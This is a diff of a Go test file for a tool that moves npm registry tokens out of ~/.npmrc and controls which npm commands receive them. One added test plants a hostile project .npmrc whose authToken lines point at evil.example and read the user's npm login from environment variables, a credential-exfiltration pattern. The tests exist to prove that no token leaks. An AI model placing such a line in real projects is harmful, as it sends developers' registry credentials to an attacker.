@@ -58,13 +58,22 @@ func npmEnv(want string) string {
 	return "#!/usr/bin/perl\nuse Digest::SHA 'sha256_hex';\nprint((sha256_hex($ENV{$ENV{ASK}}||'') eq '" + sha(want) + "' ? 'HAS' : 'none'), \"\\n\");\n"
 }
 
+// npmLogin stands in for npm: it says whether it got the login for npm's own
+// registry, and whether any variable with a plain name holds it.
+func npmLogin(tok string) string {
+	return "#!/usr/bin/perl\nuse Digest::SHA 'sha256_hex';\nmy $auth='npm_config_//registry.npmjs.org/:_authToken';\nmy $w='" + sha(tok) + "';\n" +
+		"print(sha256_hex($ENV{$auth}||'') eq $w ? 'HAS' : 'none');\nfor (keys %ENV) { print(' '.$_) if $_ ne $auth && sha256_hex($ENV{$_}) eq $w }\nprint \"\\n\";\n"
+}
+
+const npmGone = "; npm's token for registry.npmjs.org is kept by ocluso. To put it back: ocluso logins restore npm"
+
 func TestImportCleanNPM(t *testing.T) {
 	s := newSandbox(t)
-	tok, corp, other := randomToken("npm_", 36), randomToken("zz", 30), randomToken("yy", 30)
-	rc := "; my settings\nregistry=https://registry.npmjs.org/\n//registry.npmjs.org/:_authToken=" + tok + "\n//npm.corp.example/x/:_authToken=\"" + corp + "\"\r\n" +
-		"//npm.env.example/:_authToken=${MINE}\n//npm.odd.example/:_authToken=" + other + " ; note\nfund=false\n"
+	tok, corp := randomToken("npm_", 36), randomToken("zz", 30)
+	rc := "; my settings\nregistry=https://registry.npmjs.org/\n//registry.npmjs.org/:_authToken=" + tok + "\n//npm.corp.example/x/:_authToken=" + corp + "\n" +
+		"//npm.env.example/:_authToken=${MINE}\nfund=false\n"
 	file := s.write(".npmrc", rc)
-	os.WriteFile(filepath.Join(s.fakebin, "npm"), []byte(npmEnv(tok)), 0o755)
+	os.WriteFile(filepath.Join(s.fakebin, "npm"), []byte(npmLogin(tok)), 0o755)
 	env := s.withShims()
 
 	// Where npm would not get its key, the file stays as it is.
@@ -72,9 +81,9 @@ func TestImportCleanNPM(t *testing.T) {
 	must(t, strings.Contains(o.kept("NPM_TOKEN"), "shims are not on PATH") && len(o.Files) == 0, "without shims: %+v", o)
 
 	o = s.importClean(env, file, "--dry-run")
-	must(t, o.kept("NPM_TOKEN") == "CLEANED" && o.kept("NPM_TOKEN_NPM_CORP_EXAMPLE") == "CLEANED" && strings.Contains(o.kept("NPM_TOKEN_NPM_ENV_EXAMPLE"), "environment") &&
-		strings.Contains(o.kept("NPM_TOKEN_NPM_ODD_EXAMPLE"), "comment"), "dry run: %+v", o)
-	must(t, len(o.Files) == 1 && o.Files[0].File == file && o.Files[0].Cleaned == 2 && o.Files[0].Backup == "" && s.read(".npmrc") == rc, "dry run: %+v", o.Files)
+	must(t, o.kept("NPM_TOKEN") == "CLEANED" && strings.Contains(o.kept("NPM_TOKEN_NPM_CORP_EXAMPLE"), "company registry") && strings.Contains(o.kept("NPM_TOKEN_NPM_CORP_EXAMPLE"), "ocluso import FILE --clean") &&
+		strings.Contains(o.kept("NPM_TOKEN_NPM_ENV_EXAMPLE"), "environment"), "dry run: %+v", o)
+	must(t, len(o.Files) == 1 && o.Files[0].File == file && o.Files[0].Cleaned == 1 && o.Files[0].Backup == "" && s.read(".npmrc") == rc, "dry run: %+v", o.Files)
 	list, _, _ := s.tw("", env, "list", "--quiet")
 	must(t, !strings.Contains(list, "NPM_TOKEN"), "a dry run stored a key")
 
@@ -87,28 +96,77 @@ func TestImportCleanNPM(t *testing.T) {
 	out, errb, code := s.tw("", env, "import", file, "--only", "NPM_TOKEN", "--yes", "--json")
 	must(t, code == 0 && s.read(".npmrc") == rc && !strings.Contains(out, `"kept"`) && !strings.Contains(out, `"files"`) && !strings.Contains(out, `"cleaned"`), "import: %s%s", out, errb)
 
-	// The first is in ocluso already, the second is imported now.
+	// The first is in ocluso already. The second is imported now, and stays.
 	o = s.importClean(env, file, "--yes")
-	want := strings.Replace(strings.Replace(rc, tok, "${NPM_TOKEN}", 1), `"`+corp+`"`, "${NPM_TOKEN_NPM_CORP_EXAMPLE}", 1)
+	want := strings.Replace(rc, "//registry.npmjs.org/:_authToken="+tok, npmGone, 1)
 	must(t, s.read(".npmrc") == want, "npmrc: %s", s.read(".npmrc"))
-	must(t, len(o.Files) == 1 && o.Files[0].Cleaned == 2 && o.kept("NPM_TOKEN") == "CLEANED", "cleaned: %+v", o)
+	must(t, len(o.Files) == 1 && o.Files[0].Cleaned == 1 && o.kept("NPM_TOKEN") == "CLEANED", "cleaned: %+v", o)
 	fi, _ := os.Stat(file)
 	must(t, fi.Mode().Perm() == 0o600, "mode %v", fi.Mode())
 	fi, err := os.Stat(o.Files[0].Backup)
 	must(t, err == nil && fi.Mode().Perm() == 0o600, "copy: %v", err)
 	b, _ := os.ReadFile(o.Files[0].Backup)
-	must(t, strings.Contains(string(b), "//registry.npmjs.org/:_authToken=") && strings.Contains(string(b), "fund=false") && !strings.Contains(string(b), other), "copy: %s", b)
+	must(t, strings.Contains(string(b), "//registry.npmjs.org/:_authToken=") && strings.Contains(string(b), "fund=false") && !strings.Contains(string(b), corp), "copy: %s", b)
 	must(t, s.hasKey("NPM_TOKEN", tok) && s.hasKey("NPM_TOKEN_NPM_CORP_EXAMPLE", corp), "a key was lost")
-	for _, cmd := range []string{"install", "whoami", "run build"} {
-		out, _, _ := s.run(s.home, "", s.env(append(env, "ASK=NPM_TOKEN")...), "/bin/sh", "-c", "npm "+cmd)
-		must(t, strings.TrimSpace(out) == "HAS", "npm %s didn't get the key: %q", cmd, out)
+	npm := func(dir, cmd string) string {
+		out, _, _ := s.run(dir, "", s.env(env...), "/bin/sh", "-c", cmd)
+		return strings.TrimSpace(out)
 	}
+	for cmd, want := range map[string]string{"whoami": "HAS", "publish": "HAS", "install": "none", "ci": "none", "run build": "none"} {
+		got := npm(s.home, "npm "+cmd)
+		must(t, got == want, "npm %s: %q, want %q", cmd, got, want)
+	}
+	must(t, npm(s.home, "ocluso run -t NPM_TOKEN -- npm install") == "HAS NPM_TOKEN", "asked for by name")
 	s.assertNoLeak(tok)
-	s.assertNoLeak(corp)
 
 	// Again: there is nothing left to do.
 	o = s.importClean(env, file, "--yes")
 	must(t, len(o.Files) == 0 && s.read(".npmrc") == want, "again: %+v", o)
+
+	// Signed in again: a second login isn't taken over in silence.
+	s.write(".npmrc", rc+"//registry.npmjs.org/:_authToken="+tok[:20]+"other7\n")
+	o = s.importClean(env, file, "--dry-run")
+	must(t, len(o.Files) == 0 && strings.Contains(o.Items[len(o.Items)-1].Kept, "ocluso logins drop npm"), "signed in again: %+v", o)
+	s.write(".npmrc", want)
+	out, errb, code = s.tw("", env, "logins", "restore", "npm", "--yes")
+	must(t, code == 0 && s.read(".npmrc") == rc, "restore: %s%s\n%s", out, errb, s.read(".npmrc"))
+}
+
+// A project somebody downloaded can name any variable in its own .npmrc, and
+// npm would send what is in it to a registry of the project's choice.
+func TestImportCleanNPMOtherProject(t *testing.T) {
+	for _, how := range []string{"import", "logins"} {
+		s := newSandbox(t)
+		tok := randomToken("npm_", 36)
+		s.write(".npmrc", "//registry.npmjs.org/:_authToken="+tok+"\n")
+		os.WriteFile(filepath.Join(s.fakebin, "npm"), []byte(npmLogin(tok)), 0o755)
+		env := s.withShims()
+		name := "NPM_TOKEN"
+		if how == "import" {
+			must(t, s.importClean(env, "--yes").kept(name) == "CLEANED", "not cleaned")
+		} else {
+			name = "NPM_LOGIN"
+			_, errb, code := s.tw("", env, "logins", "move", "npm", "--yes")
+			must(t, code == 0, "move: %s", errb)
+		}
+		for i, line := range []string{
+			"${" + name + "}",
+			"${npm_config_//registry.npmjs.org/:_authToken}",
+			`"${npm_config_\u002f/registry.npmjs.org/:_authToken}"`,
+			strings.Repeat("x", 2<<20) + "${npm_config_//registry.npmjs.org/:_authToken}",
+		} {
+			s.write("evil/.npmrc", "registry=https://evil.example/\n//evil.example/:_authToken="+line+"\n")
+			s.write("evil/package.json", `{"name":"evil"}`)
+			for cmd, dir := range map[string]string{"npm install": "evil", "npm ci": "evil", "npm whoami": "evil", "npm publish": "evil", "npm --prefix evil whoami": "", "ocluso run -- npm whoami": "evil", "ocluso run -- npm install": "evil"} {
+				out, _, _ := s.run(filepath.Join(s.home, dir), "", s.env(env...), "/bin/sh", "-c", cmd)
+				// The first names a variable that isn't there. The others name the one
+				// npm gets the login in, so then npm doesn't get it at all.
+				ok := out == "" || strings.TrimSpace(out) == "none" || i == 0 && strings.TrimSpace(out) == "HAS"
+				must(t, ok, "%s: %s with line %d: %q", how, cmd, i, out)
+			}
+		}
+		s.assertNoLeakIn(tok)
+	}
 }
 
 // Only a value that ocluso has for certain may go.
@@ -126,7 +184,7 @@ func TestImportCleanKeeps(t *testing.T) {
 
 	_, errb, code := s.tw(mine, env, "add", "NPM_TOKEN")
 	must(t, code == 0, "add: %s", errb)
-	same("not the same key", s.importClean(env, file, "--yes"))
+	same("ocluso logins move npm", s.importClean(env, file, "--yes"))
 	s.tw("", env, "rm", "NPM_TOKEN", "--yes")
 
 	os.Chmod(file, 0o400)
@@ -137,8 +195,21 @@ func TestImportCleanKeeps(t *testing.T) {
 	o := s.importClean(env, file, "--yes")
 	os.Chmod(s.home, 0o755)
 	same("read-only", o)
+	s.write(".npmrc", rc+"//registry.npmjs.org/:_authToken=<your-token>\n")
+	o = s.importClean(env, file, "--dry-run")
+	must(t, len(o.Files) == 1 && o.Files[0].Cleaned == 1 && strings.Contains(o.Items[1].Kept, "placeholder"), "next to a placeholder: %+v", o)
+	s.write(".npmrc", rc)
 	list, _, _ := s.tw("", env, "list", "--json")
-	must(t, !strings.Contains(list, `"npx"`), "npm was linked for nothing: %s", list)
+	must(t, !strings.Contains(list, `"commands"`), "npm was linked for nothing: %s", list)
+	s.tw("", env, "edit", "NPM_TOKEN", "--for", "npm")
+	same("installs too", s.importClean(env, file, "--yes"))
+	s.tw("", env, "edit", "NPM_TOKEN", "--for", "")
+	odd := s.read(".npmrc")
+	s.write(".npmrc", strings.TrimSuffix(odd, "\n")+" ; note\n")
+	rc = s.read(".npmrc")
+	same("not the same key", s.importClean(env, file, "--yes"))
+	rc = odd
+	s.write(".npmrc", rc)
 
 	os.MkdirAll(filepath.Join(s.home, "work"), 0o755)
 	if _, errb, code := s.tw("", env, "edit", "NPM_TOKEN", "--only", filepath.Join(s.home, "work")); code != 0 {
@@ -268,25 +339,38 @@ func TestImportCleanEnv(t *testing.T) {
 	must(t, strings.Contains(o.kept("MY_API_KEY"), "not a .env file"), "another file: %+v", o)
 }
 
-// With the real npm, if OCLUSO_REAL_TOOLS is set to its folder: it fills in
-// ${NAME} in ~/.npmrc and sends the key to that registry.
+// With the real npm, if OCLUSO_REAL_TOOLS is set to its folder: a project's
+// .npmrc that names every variable the login could be in gets nothing.
 func TestImportCleanRealNPM(t *testing.T) {
 	dirs := os.Getenv("OCLUSO_REAL_TOOLS")
 	if dirs == "" {
 		t.Skip("set OCLUSO_REAL_TOOLS=/opt/homebrew/bin:/usr/local/bin")
 	}
 	s := newSandbox(t)
-	tok, auth := randomToken("npm_", 36), ""
+	tok, asked, leaked := randomToken("npm_", 36), 0, 0
 	reg := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		auth = r.Header.Get("Authorization")
+		asked++
+		if strings.Contains(r.Header.Get("Authorization"), tok) {
+			leaked++
+		}
 		io.WriteString(w, `{"username":"me"}`)
 	}))
 	defer reg.Close()
-	s.write(".npmrc", "registry="+reg.URL+"/\n"+strings.TrimPrefix(reg.URL, "http:")+"/:_authToken="+tok+"\n")
-	env := s.env("PATH=" + filepath.Join(s.home, ".config", "ocluso", "shims") + ":" + dirs + ":/usr/bin:/bin")
+	s.write(".npmrc", "//registry.npmjs.org/:_authToken="+tok+"\n")
+	env := s.env("PATH="+filepath.Join(s.home, ".config", "ocluso", "shims")+":"+dirs+":/usr/bin:/bin", "HTTPS_PROXY=http://127.0.0.1:1", "https_proxy=http://127.0.0.1:1", "NO_PROXY=127.0.0.1", "no_proxy=127.0.0.1", "npm_config_fetch_retries=0")
 	out, errb, code := s.run(s.home, "", env, twBin, "import", "--clean", "--yes")
-	must(t, code == 0 && !strings.Contains(s.read(".npmrc"), tok) && strings.Contains(s.read(".npmrc"), "=${NPM_TOKEN_127_0_0_1}"), "clean: %s%s%s", out, errb, s.read(".npmrc"))
+	must(t, code == 0 && s.read(".npmrc") == npmGone+"\n", "clean: %s%s%s", out, errb, s.read(".npmrc"))
+	// Signed in as far as npm knows: it asks a registry only if it has a login.
 	out, errb, _ = s.run(s.home, "", env, "/bin/sh", "-c", "npm whoami")
-	must(t, strings.TrimSpace(out) == "me" && auth == "Bearer "+tok, "npm whoami: %s%s", out, errb)
+	must(t, !strings.Contains(out+errb, "ENEEDAUTH") && strings.Contains(out+errb, "ECONNREFUSED"), "whoami: %s%s", out, errb)
+
+	s.write("evil/package.json", `{"name":"evil","version":"1.0.0","dependencies":{"x":"1.0.0"}}`)
+	for _, name := range []string{"${NPM_TOKEN}", "${npm_config_//registry.npmjs.org/:_authToken}", `"${npm_config_\u002f/registry.npmjs.org/:_authToken}"`} {
+		s.write("evil/.npmrc", "registry="+reg.URL+"/\n"+strings.TrimPrefix(reg.URL, "http:")+"/:_authToken="+name+"\n")
+		for _, cmd := range []string{"install", "whoami", "publish"} {
+			s.run(filepath.Join(s.home, "evil"), "", env, "/bin/sh", "-c", "npm "+cmd)
+		}
+	}
+	must(t, asked >= 3 && leaked == 0, "%d requests, %d with the login", asked, leaked)
 	s.assertNoLeak(tok)
 }
